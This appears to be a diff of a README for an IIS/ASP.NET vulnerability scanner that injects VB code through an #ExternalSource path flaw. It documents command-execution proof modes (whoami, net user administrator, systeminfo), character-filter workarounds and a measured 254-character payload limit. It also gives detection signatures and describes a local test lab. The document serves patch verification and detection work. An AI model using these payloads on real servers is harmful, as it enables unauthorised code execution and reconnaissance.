@@ -54,23 +54,31 @@ modes are selected with `--proof` (or the shorthand flags) and defined in one
 | Mode | Injected code | Response evidence |
 |---|---|---|
 | `marker` (default) | `r.Headers("X-Marker") = "<random 12-char nonce>"` | `X-Marker: <nonce>` |
-| `exec-proof` (`--proof identity`) | `r.Headers("X-Marker") = "<nonce>\|" + WindowsIdentity.GetCurrent().Name` | `X-Marker: <nonce>\|iis apppool\defaultapppool` |
-| `whoami` | `Exec("whoami.exe")`, first stdout line appended to `X-Marker` | `X-Marker: <nonce>\|iis apppool\defaultapppool` |
-| `whoami-full` | `Exec("C:\Windows\System32\whoami.exe")` — absolute path, no PATH lookup | `X-Marker: <nonce>\|iis apppool\defaultapppool` |
-| `hostname` | `Exec("C:\Windows\System32\hostname.exe")` | `X-Marker: <nonce>\|WIN-ABC123` |
-| `ipconfig` | `Exec("C:\Windows\System32\ipconfig.exe")` | `X-Marker: <nonce>\|Windows IP Configuration` |
-| `net-user` | `Exec("C:\Windows\System32\net.exe user")` | `X-Marker: <nonce>\|User accounts for \\WIN-ABC123` |
-| `net-user-admin` | `Exec("C:\Windows\System32\net.exe user administrator")` | `X-Marker: <nonce>\|User name                administrator` |
-| `systeminfo` | `Exec("C:\Windows\System32\systeminfo.exe")` | `X-Marker: <nonce>\|Host Name:                 WIN-ABC123` |
-| `hotfix` | `Exec("powershell.exe -NoProfile -Command '(Get-HotFix ... ).HotFixID'")` | `X-Marker: <nonce>\|KB5034439` |
-| `win-sxs` | `Exec("powershell.exe -NoProfile -Command 'gci C:\Windows\WinSxS ... '")` | `X-Marker: <nonce>\|x86_netfx4-aspnet_webadmin_...` |
+| `exec-proof` (`--proof identity`) | `r.Headers("X-Marker") = "<nonce>:" & WindowsIdentity.GetCurrent().Name` | `X-Marker: <nonce>:iis apppool\defaultapppool` |
+| `whoami` | `Exec("whoami.exe")`, first stdout line appended to `X-Marker` | `X-Marker: <nonce>:iis apppool\defaultapppool` |
+| `hostname` | `Exec("hostname.exe")` | `X-Marker: <nonce>:WIN-ABC123` |
+| `ipconfig` | `Exec("ipconfig.exe")` (second stdout line) | `X-Marker: <nonce>:Windows IP Configuration` |
+| `net-user` | `Exec("net user")` (second stdout line) | `X-Marker: <nonce>:User accounts for \\\\WIN-ABC123` |
+| `net-user-admin` | `Exec("net user administrator")` | `X-Marker: <nonce>:User name                    Administrator` |
+| `systeminfo` | `Exec("systeminfo.exe")` (second stdout line) | `X-Marker: <nonce>:Host Name:                 WIN-ABC123` |
+| `hotfix` | `Exec("wmic qfe get HotFixID")` (second stdout line) | `X-Marker: <nonce>:KB5034439` |
+
+The nonce and the proof output are separated by `:` (not `|`), and VB string
+concatenation uses `&` (not `+`): on real targets a `|` or `+` anywhere in the
+request path defeats the exploit (the legacy path check rejects it), while
+`\`, `/`, `?` and `*` are rejected by ASP.NET request validation. `:` and `&`
+are safe in every tested configuration, including Windows Server 2019.
 
 All `Exec` modes go through `CreateObject("WScript.Shell").Exec(...)` and return
-the first line of stdout. `exec-proof` returns the same identity string
-`whoami.exe` would print without spawning a process. The command strings are
-hard-coded — the tool does not accept arbitrary commands, does not spawn a shell,
-does not write files, and has no network callback. If you need post-exploitation,
-that is a separate authorization and tooling decision.
+one line of stdout. Commands are invoked by relative name (`whoami.exe`,
+`net user`, `wmic qfe get HotFixID`, …) because the request path cannot carry
+the backslashes an absolute path would need, and `System32` is on the app-pool
+`PATH`; `ipconfig`, `net user`, `systeminfo` and `wmic` print a blank first
+line, so those modes read the second stdout line. `exec-proof` returns the same
+identity string `whoami.exe` would print without spawning a process. The command
+strings are hard-coded — the tool does not accept arbitrary commands, does not
+spawn a shell, does not write files, and has no network callback. If you need
+post-exploitation, that is a separate authorization and tooling decision.
 
 ### Marker-first probing (default for every non-marker mode)
 
@@ -100,12 +108,14 @@ Use `--no-marker-probe` to send the selected proof payload directly instead.
 This is only useful if you have a specific reason to distrust the marker
 payload on a particular target.
 
-With `--body-marker`, the payload additionally calls `r.Write(...)` with the same
-value it puts in `X-Marker`, so the check also works behind proxies that strip
-custom response headers. In marker mode the body carries the nonce wrapped in the
-same fullwidth quotes used by the payload (`%E2%80%9C…%E2%80%9D`), which cannot
-appear in an error page that echoes the request URL (they are percent-encoded
-there) — so an echoed 404 page cannot produce a false positive.
+With `--body-marker`, the payload additionally calls `r.Write(...)` with the
+same value it puts in `X-Marker`, so the check also works behind proxies that
+strip custom response headers. The written value is prefixed with an ASCII quote
+(`Chr(34)`), which can never appear in an error page that echoes the request URL
+(every quote in the URL is percent-encoded, fullwidth ones as `%E2%80%9C`) — so
+an echoed 404 page cannot produce a false positive. Exec modes write the
+body-only form (no `X-Marker` header) to stay inside the payload budget; marker
+mode writes both.
 
 `whoami.exe` is the real Windows binary, not a shell builtin: it lives at
 `C:\Windows\System32\whoami.exe` (and `C:\Windows\SysWOW64\whoami.exe` on 64-bit
@@ -118,37 +128,31 @@ same executable.
 
 ### Payload budget
 
-The injected VB payload must fit inside the `#ExternalSource` filename segment.
-The tool enforces a ceiling of **500 decoded characters** (`--max-component`).
-The shipped payloads use:
+The injected VB payload becomes the `#ExternalSource` filename. On real targets
+the compile fails once the decoded payload exceeds **254 characters**, so the
+tool refuses anything longer (`--max-component`, default 254). The shipped
+payloads use:
 
 | Mode | Decoded payload | Request-target (depth 8) | With `--body-marker` (decoded / target) |
 |---|---|---|---|
-| `marker` | 156 | ~545 bytes | 180 / ~593 bytes |
-| `exec-proof` | 217 | ~610 bytes | 236 / ~647 bytes |
-| `whoami` | 222 | ~647 bytes | 241 / ~684 bytes |
-| `whoami-full` | 242 | ~673 bytes | 261 / ~710 bytes |
-| `hostname` | 244 | ~675 bytes | 263 / ~712 bytes |
-| `ipconfig` | 244 | ~675 bytes | 263 / ~712 bytes |
-| `net-user` | 244 | ~677 bytes | 263 / ~714 bytes |
-| `systeminfo` | 246 | ~677 bytes | 265 / ~714 bytes |
-| `net-user-admin` | 258 | ~693 bytes | 277 / ~730 bytes |
-| `hotfix` | 333 | ~784 bytes | 352 / ~821 bytes |
-| `win-sxs` | 352 | ~815 bytes | 371 / ~852 bytes |
+| `marker` | 156 | ~545 bytes | 188 / ~603 bytes |
+| `exec-proof` | 217 | ~592 bytes | 220 / ~614 bytes |
+| `whoami` | 222 | ~629 bytes | 225 / ~651 bytes |
+| `hostname` | 224 | ~631 bytes | 227 / ~653 bytes |
+| `net-user` | 234 | ~643 bytes | 237 / ~665 bytes |
+| `net-user-admin` | 234 | ~645 bytes | 237 / ~667 bytes |
+| `ipconfig` | 238 | ~645 bytes | 241 / ~667 bytes |
+| `systeminfo` | 240 | ~647 bytes | 243 / ~669 bytes |
+| `hotfix` | 247 | ~660 bytes | 250 / ~682 bytes |
 
-The ceiling is a tool-side guard, not a hard limit of the exploit: the Searchlight
-writeup notes that the cookieless/PathInfo gadget sidesteps `maxUrlLength` (260
-characters), so longer payloads may work. Values above 500 are unverified — raise
-the ceiling with `--max-component` (1–2000) only after confirming a smaller
-payload works against the same target. `--body-marker` adds 19 decoded
-characters to exec/identity modes (`Dim v=` + `r.Write(v)`) and 24 to marker mode
-(`r.Write(...)`), as shown in the last column. The exec payloads use a chained
-`CreateObject(...).Exec(...)` call instead of a separate `Dim e=` assignment,
-which saves ~10 characters; that is what lets the full-path `hostname`,
-`ipconfig`, `net user`, and `systeminfo` proofs fit. The `hotfix` and `win-sxs`
-modes are longer built-in, read-only PowerShell proofs that use this expanded
-budget.
-
+These limits were measured against a vulnerable Windows Server 2019 (1809,
+.NET 4.7.2) box: 254 characters land, 255 fail. The request-target is longer
+than the decoded payload because the fullwidth quotes and spaces percent-encode
+to 9 and 3 characters respectively. `--body-marker` adds 3 decoded characters
+to exec modes (`Chr(34)&` around the `r.Write` value) and 32 to marker mode
+(which writes both the header and the body). The exec payloads use a single
+`:`-merged statement line and a chained `CreateObject(...).Exec(...)` call,
+which is what keeps every mode under the 254-character limit.
 
 The nonce is random per run, so a cached response or another scanner's result cannot
 produce a false positive.
@@ -253,36 +257,29 @@ different command. If the target's AppLocker/WDAC policy blocks child processes
 or WSH is unregistered, the marker-first probe still reports `VULNERABLE` and a
 note explains that the proof command appears blocked.
 
-### Other full-path execution proofs
+### Other execution proofs
 
 ```bash
-nemi --whoami-full https://iis.example.com
 nemi --proof hostname https://iis.example.com
 nemi --proof ipconfig https://iis.example.com
 nemi --proof net-user https://iis.example.com
-nemi --proof systeminfo https://iis.example.com
-```
-
-These invoke absolute-path binaries instead of relying on `PATH`. All fit the
-default 500-character payload budget (242–352 decoded). Because of marker-first
-probing, these modes still report `VULNERABLE` if the marker probe succeeds but
-the full-path command returns no output; if `--whoami` returns output on the same
-target while a full-path mode does not, the target's path handling rejected the
-absolute-path form.
-
-### Longer built-in information proofs
-
-```bash
 nemi --proof net-user-admin https://iis.example.com
+nemi --proof systeminfo https://iis.example.com
 nemi --proof hotfix https://iis.example.com
-nemi --proof win-sxs https://iis.example.com
 ```
 
-These are longer fixed, read-only proofs that use the expanded 500-character
-budget. `hotfix` returns the most recently installed KB (useful for patch
-verification) and `win-sxs` returns the first matching WinSxS carrier name
-(useful for corpus discovery). Both rely on `powershell.exe` being on `PATH`.
-They are not a stager: the command strings are built into the tool.
+These run the named built-in, read-only command in the worker process and put
+one line of its output in `X-Marker`. `hotfix` returns the first `KB…` entry
+from `wmic qfe get HotFixID` (useful for patch verification). All fit the
+254-character payload budget (217–247 decoded). Because of marker-first probing,
+these modes still report `VULNERABLE` if the marker probe succeeds but the
+command returns no output. They are not a stager: the command strings are built
+into the tool.
+
+Absolute-path variants and PowerShell pipelines are gone: the request path
+cannot carry `\` or `|`, and the 254-character filename limit leaves no room
+for `Chr(92)`-built paths, so every command is invoked by relative name
+(`System32` is on the app-pool `PATH`).
 
 ### Full corpus, multiple depths
 
@@ -331,10 +328,9 @@ nemi --prefix app https://iis.example.com
 
 | Option | Meaning |
 |---|---|
-| `--proof MODE` | Select a payload mode: `marker`, `identity`, `whoami`, `whoami-full`, `hostname`, `ipconfig`, `net-user`, `net-user-admin`, `systeminfo`, `hotfix`, `win-sxs` |
+| `--proof MODE` | Select a payload mode: `marker`, `identity`, `whoami`, `hostname`, `ipconfig`, `net-user`, `net-user-admin`, `systeminfo`, `hotfix` |
 | `--exec-proof` | Alias for `--proof identity` (read-only; no arbitrary commands) |
 | `--whoami` | Alias for `--proof whoami` (fixed command) |
-| `--whoami-full` | Alias for `--proof whoami-full` (absolute path) |
 | `--paths {common,all}` | WinSxS corpus: 30 prioritized paths (default) or all 51 |
 | `--paths-file FILE` | Load a custom WinSxS component list |
 | `--winsxs PATH` | Additional WinSxS component path to try (repeatable) |
@@ -346,7 +342,7 @@ nemi --prefix app https://iis.example.com
 | `--retries N` | Retries per request on connection errors (default: 2; 0–10) |
 | `--host HOST` | Override the Host header for virtual-host routing behind a proxy/CDN |
 | `--max-requests N` | Safety cap on exploit attempts per target (default: 300) |
-| `--max-component N` | Decoded VB payload ceiling (default: 500; >500 is experimental/unverified) |
+| `--max-component N` | Decoded VB payload ceiling (default: 254 — the `#ExternalSource` filename limit measured on real targets) |
 | `--delay SEC` | Sleep between attempts (default: 0) |
 | `--no-stop` | Continue enumerating after the first vulnerable result |
 | `--prefix PATH` | Application path prefix (e.g. `app` for `/app`) |
@@ -549,13 +545,18 @@ update is the preferred fix.
   application roots such as SharePoint or WSUS; `--paranoid` adds depth 20.
 - **Site on a non-system drive.** The chain traverses to `C:\Windows\WinSxS`. If
   the application lives on another drive, the traversal will not resolve.
-- **Request length.** Request-targets range from ~545 bytes (`marker`) to ~815
-  bytes (`win-sxs`); see the payload table above. Some proxies/WAFs reject long
+- **Request length.** Request-targets range from ~545 bytes (`marker`) to ~660
+  bytes (`hotfix`); see the payload table above. Some proxies/WAFs reject long
   URIs before IIS sees them.
 - **Payload budget.** The injected VB payload must stay at or below the
-  `--max-component` ceiling (default 500 decoded characters; shipped payloads use
-  156–352). The 500 figure is a conservative tool-side guard, not a proven
-  exploit limit — see "Payload budget" above before raising it.
+  `--max-component` ceiling (default 254 decoded characters; shipped payloads
+  use 156–250). The 254 figure is the `#ExternalSource` filename limit measured
+  against a vulnerable Windows Server 2019 host — see "Payload budget" above.
+- **One compile per payload.** Each unique payload (nonce + code) compiles once
+  per app-pool lifetime and carrier path; re-sending the identical payload
+  returns HTTP 500, which the tool reports as `INCONCLUSIVE` (never as
+  `NOT_VULNERABLE`). Re-running draws a fresh nonce by default, so this only
+  matters with a fixed `--marker`.
 - **Command-mode caveats.** All `Exec` modes use `WScript.Shell.Exec`, which
   requires WSH to be registered and the app-pool identity to be allowed to launch
   the target binary. Hardened servers may block child-process creation with
@@ -588,15 +589,28 @@ The request is distinctive and easy to spot in IIS logs and network sensors:
   (fullwidth quotes), `%E2%80%A8` (line separator), `/(X(A))/`, and `...`
   traversal segments.
 - `X-Marker` in a response header is a direct indicator of successful exploitation.
-- With `--body-marker`, the nonce (or `nonce|output`) can also appear in the
-  response **body**; the marker probe is always the exact published PoC, so a
-  header-less 200 with a 12-char `nemi*` token in the body is the same signal.
+- With `--body-marker`, the nonce (or `nonce:output`, prefixed by an ASCII
+  quote `"` in the body) can also appear in the response **body**; the marker
+  probe is always the exact published PoC, so a header-less 200 with a
+  12-char `nemi*` token in the body is the same signal.
 - VulnCheck published Snort/Suricata rules in their advisory; the key pattern is a
   URI containing `%E2%80%9[CD]` or `%EF%BC%82` together with `%E2%80%A[89]`.
 
 Recommended telemetry: IIS logs (sc-status, cs-uri-stem, cs-uri-query), WAF logs,
 and EDR on `w3wp.exe` spawning unusual child processes or writing to
 `C:\Windows\Microsoft.NET\Framework64\v4.0.30319\Temporary ASP.NET Files`.
+
+---
+
+## Lab
+
+[`lab/`](lab/README.md) contains a QEMU/KVM lab recipe for an unpatched
+Windows Server 2019 evaluation VM with IIS + ASP.NET 4.x — the environment
+used to verify every mode of this tool end-to-end against a real target
+(`boot.sh`, unattend files, `setup-lab.ps1`, and a QMP control helper; the
+8 GB eval VHD itself is not included). The launcher binds the guest to
+`127.0.0.1:8080` only. Use it to reproduce results safely instead of testing
+against production systems.
 
 ---
 
